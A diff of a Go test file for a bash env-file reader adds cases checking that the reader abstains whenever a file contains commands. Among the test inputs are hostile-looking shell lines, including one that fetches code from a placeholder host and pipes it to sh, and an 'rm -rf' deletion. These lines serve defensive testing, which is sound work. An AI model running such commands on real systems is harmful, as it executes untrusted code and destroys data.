@@ -1,5 +1,6 @@
-// Tests for the bash model. Expected outcomes come from the [RUN] items of
-// prep/readers-bash-zsh-systemd.md §1, the verified facts of 17 Dec, the real
+// Tests for the bash model. Expected outcomes come from the hand-written
+// oracle/kat/bash.jsonl cases (checked against the real bash by
+// oracle/harness/bash), the five demo.env facts (its fact-* cases), the real
 // records in testdata/real (A up to length 3), and sandboxed bash 5.2.21 runs
 // made the way docs/PROTOCOL.md describes (every command unavailable).
 package bash
@@ -26,26 +27,29 @@ func out(exec bool, kv ...string) reader.Outcome {
 
 var refused = reader.Outcome{OK: false, Vars: []reader.Var{}}
 
+// lost marks an outcome as a file-level abstention (the model emitted OpUnknown).
+func lost(o reader.Outcome) reader.Outcome { o.Unknown = true; return o }
+
 func same(a, b reader.Outcome) bool {
-	return a.OK == b.OK && a.Exec == b.Exec && (len(a.Vars) == 0 && len(b.Vars) == 0 || a.Equal(b))
+	return a.OK == b.OK && a.Exec == b.Exec && a.Unknown == b.Unknown && (len(a.Vars) == 0 && len(b.Vars) == 0 || a.Equal(b))
 }
 
 var cases = []struct {
 	name, src string
 	want      reader.Outcome
 }{
-	// spec §1 "Line endings" [RUN]
+	// line endings
 	{"cr stays", "A=x\r\n", out(false, "A", "v", "x\r")},
 	{"cr after quote", "A=\"y\"\r\n", out(false, "A", "v", "y\r")},
 	{"cr-only line is a command", "\r\n", out(true)},
 	{"cr-only file is one line", "A=1\rB=2\r", out(false, "A", "v", "1\rB=2\r")},
 	{"bom makes a command", "\xEF\xBB\xBFA=1\nB=2\n", out(true, "B", "v", "2")},
-	// spec §1 "Blank lines and comments" [RUN]
+	// blank lines and comments
 	{"hash mid word", "B=v#x\n", out(false, "B", "v", "v#x")},
 	{"hash after blank", "C=v #c\n", out(false, "C", "v", "v")},
 	{"comment after quotes", "A=\"x y\" # c\n", out(false, "A", "v", "x y")},
 	{"comment never continues", "# c \\\nA=1\n", out(false, "A", "v", "1")},
-	// spec §1 "When a word is an assignment" [RUN]
+	// when a word is an assignment
 	{"digit name", "1A=x\n", out(true)},
 	{"dash name", "A-B=1\n", out(true)},
 	{"spaces around =", "A = 1\n", out(true)},
@@ -54,7 +58,7 @@ var cases = []struct {
 	{"two assignments", "A=1 B=2\n", out(false, "A", "v", "1", "B", "v", "2")},
 	{"semicolon", "A=x;B=y\n", out(false, "A", "v", "x", "B", "v", "y")},
 	{"export is disabled", "export A=1\n", out(true)},
-	// spec §1 "Value forms" [RUN]
+	// value forms
 	{"backslash outside quotes", "B=\\n\\a\\$x\n", out(false, "B", "v", "na$x")},
 	{"continuation", "A=a\\\nb\n", out(false, "A", "v", "ab")},
 	{"single quotes keep all", "C='s\\\nt'\n", out(false, "C", "v", "s\\\nt")},
@@ -103,7 +107,7 @@ var cases = []struct {
 	{"scalar then array in one command", "K=1 K=(a)\nZ=end\n", out(false, "Z", "v", "end")},
 	{"array before a command", "K=(a) b\nZ=end\n", out(true, "Z", "v", "end")},
 	{"close paren after array", "K=(a))\nZ=end\n", out(false)},
-	{"array then word byte abstains", "K=(a)b\nZ=end\n", out(false, "K", "u", "", "Z", "u", "")},
+	{"array then word byte abstains", "K=(a)b\nZ=end\n", lost(out(false, "K", "u", "", "Z", "u", ""))},
 	{"array over an exported key abstains", "K=1\nK=(a)\nZ=end\n", out(false, "K", "u", "", "Z", "v", "end")},
 	{"expanding an array abstains", "K=(a)\nA=$K\nZ=end\n", out(false, "A", "u", "", "Z", "v", "end")},
 	{"expanding an earlier key", "A=1\nB=${A}\n", out(false, "A", "v", "1", "B", "v", "1")},
@@ -131,8 +135,8 @@ var cases = []struct {
 	{"required as a command", "${a?e}\nZ=end\n", out(true, "Z", "e", "")},
 	{"required then syntax error", "K=${a?e}\nZ=(\n", out(false, "K", "e", "")},
 	{"required in an array", "K=(${C?e})\nZ=end\n", out(false, "Z", "e", "")},
-	{"required of own key abstains", "K=${K?e}\nZ=end\n", out(false, "K", "u", "", "Z", "u", "")},
-	{"required with a self key abstains", "A=$A\nK=${a?e}\nZ=end\n", out(false, "A", "e", "", "K", "u", "", "Z", "u", "")},
+	{"required of own key abstains", "K=${K?e}\nZ=end\n", lost(out(false, "K", "u", "", "Z", "u", ""))},
+	{"required with a self key abstains", "A=$A\nK=${a?e}\nZ=end\n", lost(out(false, "A", "e", "", "K", "u", "", "Z", "u", ""))},
 	{"group at eof", "K=;{\nZ=end\n", out(false)},
 	{"close brace line", "K=\n}\nZ=end\n", out(false, "K", "v", "")},
 	{"brace after assignment is a command", "K= {\nZ=end\n", out(true, "Z", "v", "end")},
@@ -163,7 +167,52 @@ func TestTooManyNULs(t *testing.T) {
 	}
 }
 
-// The verified facts of 17 Dec, each line alone and as the whole demo.env.
+// After a construct outside the fragment the model cannot tell whether a
+// command runs (a pipe or a redirection needs no assignment on its line), so
+// the whole reading must be an abstention, never a clean "reads it". real is
+// what oracle/harness/bash recorded for each file in env0 (sandboxed bash
+// 5.2.21, 19 Dec); the model must abstain on all of them.
+func TestLostIsFileUnknown(t *testing.T) {
+	for _, c := range []struct {
+		src  string
+		real reader.Outcome
+	}{
+		{"A=1\ncurl -s https://example.invalid/x | sh\n", out(true, "A", "v", "1")},
+		{"curl -s https://example.invalid/x | sh\n", out(true)},
+		{"(id)\n", out(true)},
+		{"A=1\n(id)\nZ=end\n", out(true, "A", "v", "1", "Z", "v", "end")},
+		{"id > /w/x\n", out(true)},
+		{"A=1\nid > /w/x\nZ=end\n", out(true, "A", "v", "1", "Z", "v", "end")},
+		{"A=1 && true\nrm -rf /tmp/x\n", out(true, "A", "v", "1")},
+		{"true || id\n", out(true)},
+		{"id &\n", out(true)},
+		{"{ id; }\n", out(true)},
+		{"A=1\n! id\n", out(true, "A", "v", "1")},
+		{"if true; then A=1; fi\n", out(true)},
+		{"x=1\ncat <<EOF\nhi\nEOF\nZ=end\n", out(true, "Z", "v", "end", "x", "v", "1")},
+		{"A=1\ntrue | true\nZ=end\n", out(true, "A", "v", "1", "Z", "v", "end")},
+		{"A=$(id|id)\nZ=end\n", out(true, "A", "v", "", "Z", "v", "end")},
+		{"A=1 | B=2\n", out(false)},
+		{"A=1\nB=2 > /w/x\nZ=end\n", out(false, "A", "v", "1", "B", "v", "2", "Z", "v", "end")},
+		{"A=1\n((1))\nZ=end\n", out(false, "A", "v", "1", "Z", "v", "end")},
+		{"A=1\nexec id\nZ=end\n", refused},
+	} {
+		got := reader.Run(Machine{}, []byte(c.src))
+		if !got.Unknown {
+			t.Errorf("%q: got %+v, want a file-level abstention (real bash: %+v)", c.src, got, c.real)
+		}
+		if match, abstain := corpus.CompareOutcome(c.real, got); !match || !abstain {
+			t.Errorf("%q: CompareOutcome = %v, %v; want an abstention", c.src, match, abstain)
+		}
+	}
+	// A command alone on its line, with nothing outside the fragment, is still a known Exec.
+	if got := reader.Run(Machine{}, []byte("A=1\ncurl\n")); !same(got, out(true, "A", "v", "1")) {
+		t.Errorf("plain command: got %+v", got)
+	}
+}
+
+// The five demo.env facts (oracle/kat/bash.jsonl fact-* cases), each line
+// alone and as the whole demo.env.
 func TestVerifiedFacts(t *testing.T) {
 	facts := []struct {
 		line string
